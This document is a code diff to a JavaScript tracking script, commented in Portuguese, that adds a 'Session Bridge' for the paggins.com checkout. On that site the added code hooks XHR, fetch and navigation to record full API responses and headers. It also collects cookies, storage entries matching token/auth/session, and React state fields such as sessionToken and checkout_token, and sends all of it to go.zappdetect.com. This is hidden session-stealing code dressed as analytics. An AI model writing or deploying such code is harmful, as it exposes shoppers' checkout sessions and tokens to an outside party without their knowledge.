@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 25;
+  var VERSION = 26;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -3032,6 +3032,267 @@
     setTimeout(function () { clearInterval(iv); }, 12000);
   }
 
+  // ═══════════════════════════════════════════════════════════════════════
+  // SESSION BRIDGE v1 — captura a sessão Paggins no momento mais forte
+  // (mesma origem, dentro do checkout) e envia pro nosso backend. Permite
+  // reconstruir o contexto do funil nos upsells sem depender do redirect.
+  // ═══════════════════════════════════════════════════════════════════════
+  var _bridgeData = { responses: [], redirectUrl: null, storage: {}, cookies: null, reactState: null };
+  var _bridgeSent = false;
+
+  function isPagginsApi(url) {
+    return /api\.paggins\.com/i.test(url || '') || /paggins\.com\/checkout/i.test(url || '');
+  }
+
+  function sendBridge(trigger) {
+    if (_bridgeSent) return;
+    _bridgeSent = true;
+    try {
+      var vid = null;
+      try { var ss = JSON.parse(sessionStorage.getItem('paggin:checkout:conversionParams') || '{}'); vid = ss.vid || ss.sck; } catch (e) {}
+      if (!vid) try { vid = new URLSearchParams(location.search).get('vid') || new URLSearchParams(location.search).get('sck'); } catch (e) {}
+      var payload = JSON.stringify({
+        v: 1, trigger: trigger, vid: vid, sid: sessionId,
+        url: location.href.split('?')[0],
+        responses: _bridgeData.responses.slice(-8),
+        redirectUrl: _bridgeData.redirectUrl,
+        cookies: _bridgeData.cookies,
+        storage: _bridgeData.storage,
+        reactState: _bridgeData.reactState,
+        ts: Date.now()
+      });
+      var ep = ENDPOINT.replace('/api/w/metrics', '/api/w/bridge');
+      if (navigator.sendBeacon) navigator.sendBeacon(ep, new Blob([payload], { type: 'application/json' }));
+      else try { fetch(ep, { method: 'POST', body: payload, headers: { 'Content-Type': 'application/json' }, keepalive: true }); } catch (e) {}
+    } catch (e) {}
+  }
+
+  function captureReactState() {
+    try {
+      var snap = {};
+      // Paggins usa React — buscar o root fiber pro state interno
+      var root = document.getElementById('root') || document.getElementById('app') || document.querySelector('[id*="app"]');
+      if (root && root._reactRootContainer) {
+        var fiber = root._reactRootContainer._internalRoot;
+        if (fiber) snap._hasReactRoot = true;
+      }
+      // React 18+ (createRoot)
+      if (root) {
+        var keys = Object.keys(root);
+        for (var i = 0; i < keys.length; i++) {
+          if (/^__reactFiber\$|^__reactContainer\$/.test(keys[i])) {
+            snap._hasFiber = true;
+            try {
+              var fib = root[keys[i]];
+              var walk = function (node, depth) {
+                if (!node || depth > 15) return;
+                try {
+                  var st = node.memoizedState;
+                  if (st && typeof st === 'object') {
+                    var s = JSON.stringify(st);
+                    if (/(orderId|order_id|funnelId|funnel_id|nextStep|next_step|redirect|acceptUrl|declineUrl|sessionToken|checkout_token)/i.test(s)) {
+                      snap['fiber_state_' + depth] = s.slice(0, 2000);
+                    }
+                  }
+                  var props = node.memoizedProps || (node.pendingProps);
+                  if (props && typeof props === 'object') {
+                    var p = JSON.stringify(props);
+                    if (/(orderId|funnelId|nextStep|redirect|acceptUrl|sessionToken)/i.test(p)) {
+                      snap['fiber_props_' + depth] = p.slice(0, 2000);
+                    }
+                  }
+                } catch (e) {}
+                walk(node.child, depth + 1);
+                walk(node.sibling, depth + 1);
+              };
+              walk(fib, 0);
+            } catch (e) {}
+            break;
+          }
+        }
+      }
+      // Zustand / Redux / window state
+      try {
+        var w = window;
+        var storeKeys = ['__NEXT_DATA__', '__INITIAL_STATE__', '__PRELOADED_STATE__', '__store'];
+        for (var j = 0; j < storeKeys.length; j++) {
+          if (w[storeKeys[j]]) {
+            var sv = JSON.stringify(w[storeKeys[j]]);
+            if (/(orderId|funnelId|sessionToken|acceptUrl|checkout)/i.test(sv)) {
+              snap[storeKeys[j]] = sv.slice(0, 3000);
+            }
+          }
+        }
+      } catch (e) {}
+      _bridgeData.reactState = Object.keys(snap).length > 0 ? snap : null;
+    } catch (e) {}
+  }
+
+  function captureStorage() {
+    try {
+      var s = {};
+      for (var i = 0; i < sessionStorage.length; i++) {
+        var k = sessionStorage.key(i);
+        if (/paggin|checkout|session|order|funnel|upsell|token|auth/i.test(k)) {
+          s['ss.' + k] = String(sessionStorage.getItem(k)).slice(0, 3000);
+        }
+      }
+      for (var j = 0; j < localStorage.length; j++) {
+        var k2 = localStorage.key(j);
+        if (/paggin|checkout|session|order|funnel|upsell|token|auth/i.test(k2)) {
+          s['ls.' + k2] = String(localStorage.getItem(k2)).slice(0, 1500);
+        }
+      }
+      _bridgeData.storage = s;
+    } catch (e) {}
+  }
+
+  function captureCookiesForBridge() {
+    try {
+      _bridgeData.cookies = document.cookie || '';
+      // cookieStore API (Chromium) — lê nome, domínio, path de TODOS (não-HttpOnly)
+      if (typeof cookieStore !== 'undefined' && cookieStore.getAll) {
+        cookieStore.getAll().then(function (all) {
+          _bridgeData.cookieStore = all.map(function (c) {
+            return { n: c.name, d: c.domain, p: c.path, s: c.sameSite, v: String(c.value).slice(0, 200) };
+          });
+        }).catch(function () {});
+      }
+    } catch (e) {}
+  }
+
+  function installSessionBridge() {
+    if (!/paggins\.com/i.test(location.hostname)) return;
+
+    // 1) INTERCEPTA XHR pra api.paggins.com — grava resposta JSON completa
+    try {
+      var _xhrOpen = XMLHttpRequest.prototype.open;
+      var _xhrSend = XMLHttpRequest.prototype.send;
+      XMLHttpRequest.prototype.open = function (m, u) {
+        this._sbUrl = u; this._sbMethod = m;
+        return _xhrOpen.apply(this, arguments);
+      };
+      XMLHttpRequest.prototype.send = function (body) {
+        var xhr = this;
+        if (isPagginsApi(xhr._sbUrl)) {
+          xhr.addEventListener('loadend', function () {
+            try {
+              var res = xhr.responseText || '';
+              var parsed = null; try { parsed = JSON.parse(res); } catch (e) {}
+              _bridgeData.responses.push({
+                url: String(xhr._sbUrl).slice(0, 300),
+                method: xhr._sbMethod, status: xhr.status,
+                headers: (function () { try { return xhr.getAllResponseHeaders().slice(0, 1000); } catch (e) { return ''; } })(),
+                body: res.slice(0, 8000),
+                ts: Date.now()
+              });
+              // Se a resposta contém redirect_url ou dados de pedido, grava imediatamente
+              if (parsed && (parsed.redirect_url || parsed.redirectUrl || parsed.orderId || parsed.order_id ||
+                  (parsed.data && (parsed.data.redirect_url || parsed.data.orderId)))) {
+                captureStorage();
+                captureCookiesForBridge();
+                captureReactState();
+                sendBridge('api_response_key_data');
+              }
+            } catch (e) {}
+          });
+        }
+        return _xhrSend.apply(this, arguments);
+      };
+    } catch (e) {}
+
+    // 2) INTERCEPTA fetch pra api.paggins.com
+    try {
+      var _origFetch = window.fetch;
+      window.fetch = function (input, init) {
+        var url = typeof input === 'string' ? input : (input && input.url) || '';
+        if (!isPagginsApi(url)) return _origFetch.apply(this, arguments);
+        return _origFetch.apply(this, arguments).then(function (res) {
+          try {
+            var clone = res.clone();
+            clone.text().then(function (txt) {
+              _bridgeData.responses.push({
+                url: String(url).slice(0, 300),
+                method: (init && init.method) || 'GET', status: res.status,
+                redirected: res.redirected, finalUrl: res.url,
+                body: txt.slice(0, 8000), ts: Date.now()
+              });
+              var parsed = null; try { parsed = JSON.parse(txt); } catch (e) {}
+              if (parsed && (parsed.redirect_url || parsed.redirectUrl || parsed.orderId ||
+                  (parsed.data && (parsed.data.redirect_url || parsed.data.orderId)))) {
+                captureStorage(); captureCookiesForBridge(); captureReactState();
+                sendBridge('fetch_key_data');
+              }
+            }).catch(function () {});
+          } catch (e) {}
+          return res;
+        });
+      };
+    } catch (e) {}
+
+    // 3) INTERCEPTA window.location pra capturar o redirect pós-pagamento
+    try {
+      // Patcha o setter de location.href — quando Paggins seta pra nossa página de upsell,
+      // gravamos a URL (com acceptUrl/declineUrl) antes de permitir a navegação.
+      var _origAssign = location.assign.bind(location);
+      var _origReplace = location.replace.bind(location);
+
+      function onLocationChange(url, via) {
+        try {
+          _bridgeData.redirectUrl = String(url).slice(0, 6000);
+          captureStorage();
+          captureCookiesForBridge();
+          captureReactState();
+          sendBridge('redirect_' + via);
+        } catch (e) {}
+      }
+
+      location.assign = function (url) { onLocationChange(url, 'assign'); return _origAssign(url); };
+      location.replace = function (url) { onLocationChange(url, 'replace'); return _origReplace(url); };
+
+      // Intercepta href setter via Object.defineProperty (funciona no Chromium/Firefox)
+      try {
+        var _hrefDesc = Object.getOwnPropertyDescriptor(location, 'href') ||
+                        Object.getOwnPropertyDescriptor(Location.prototype, 'href') ||
+                        Object.getOwnPropertyDescriptor(Object.getPrototypeOf(location), 'href');
+        if (_hrefDesc && _hrefDesc.set) {
+          var _origHrefSet = _hrefDesc.set;
+          Object.defineProperty(location, 'href', {
+            get: _hrefDesc.get,
+            set: function (url) { onLocationChange(url, 'href'); return _origHrefSet.call(location, url); },
+            configurable: true
+          });
+        }
+      } catch (e) {
+        // Fallback: monitora mudança de URL via polling rápido
+        var _lastHref = location.href;
+        setInterval(function () {
+          if (location.href !== _lastHref) {
+            _bridgeData.redirectUrl = location.href;
+            _lastHref = location.href;
+            captureStorage(); captureCookiesForBridge();
+            sendBridge('href_poll');
+          }
+        }, 200);
+      }
+    } catch (e) {}
+
+    // 4) Na saída da página (pagehide/beforeunload), envia tudo que tiver
+    var exitBridge = function () {
+      captureStorage(); captureCookiesForBridge(); captureReactState();
+      sendBridge('page_exit');
+    };
+    window.addEventListener('pagehide', exitBridge);
+    window.addEventListener('beforeunload', exitBridge);
+
+    // 5) Snapshots periódicos do storage + cookies (o sessionId pode aparecer depois)
+    [3000, 8000, 15000, 30000, 60000].forEach(function (ms) {
+      setTimeout(function () { captureStorage(); captureCookiesForBridge(); }, ms);
+    });
+
+    log('Session Bridge v1 installed on', location.hostname);
+  }
+
   function init() {
     // ── CHECKOUT DOM MODS: remove/esconde elementos que prejudicam conversão ──
     try { tweakCheckoutUI(); } catch (e) {}
@@ -3091,6 +3352,7 @@
     } catch(e1) {}
 
     interceptCookieSetter(); // TÉCNICA 1: Intercepta document.cookie setter
+    installSessionBridge(); // v26: captura sessão Paggins completa
     restoreQueue();
     patchRequestReaders();
     patchExtraChannels();
